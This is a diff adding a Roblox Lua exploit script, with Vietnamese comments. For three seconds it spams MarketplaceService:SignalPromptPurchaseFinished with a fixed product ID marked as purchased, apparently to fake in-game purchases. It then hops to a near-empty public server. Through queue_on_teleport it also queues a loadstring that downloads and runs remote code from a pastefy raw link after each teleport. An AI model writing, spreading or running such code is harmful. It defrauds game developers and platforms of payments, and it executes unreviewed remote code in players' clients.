@@ -1,0 +1,42 @@
+local Players = game:GetService("Players")
+local MarketplaceService = game:GetService("MarketplaceService")
+local TeleportService = game:GetService("TeleportService")
+local HttpService = game:GetService("HttpService")
+
+local player = Players.LocalPlayer
+local FIXED_ID = 82120626157139
+local PLACE_ID = game.PlaceId
+local SPAM_TIME = 3
+local DELAY = 0.05  -- Delay thô, nhanh nhưng không lag
+
+-- Queue như InfY, load từ raw link (thay bằng pastebin raw của code này)
+if queue_on_teleport then
+    queue_on_teleport([[loadstring(game:HttpGet("https://pastefy.app/s4eJKnd9/raw"))()]])
+end
+
+local function serverHop()
+    local url = "https://games.roblox.com/v1/games/" .. PLACE_ID .. "/servers/Public?sortOrder=Desc&limit=100"
+    local success, data = pcall(function()
+        return HttpService:JSONDecode(game:HttpGet(url))
+    end)
+    if success and data and data.data then
+        table.sort(data.data, function(a, b) return a.playing < b.playing end)  -- Hop server vắng
+        for _, server in ipairs(data.data) do
+            if server.playing < server.maxPlayers and server.id ~= game.JobId then
+                TeleportService:TeleportToPlaceInstance(PLACE_ID, server.id, player)
+                return
+            end
+        end
+    end
+    TeleportService:Teleport(PLACE_ID, player)
+end
+
+-- Spam điên cuồng rồi hop
+local startTime = tick()
+while tick() - startTime < SPAM_TIME do
+    MarketplaceService:SignalPromptPurchaseFinished(player, FIXED_ID, true)
+    task.wait(DELAY)
+end
+serverHop()
+wait(3)
+serverHop()
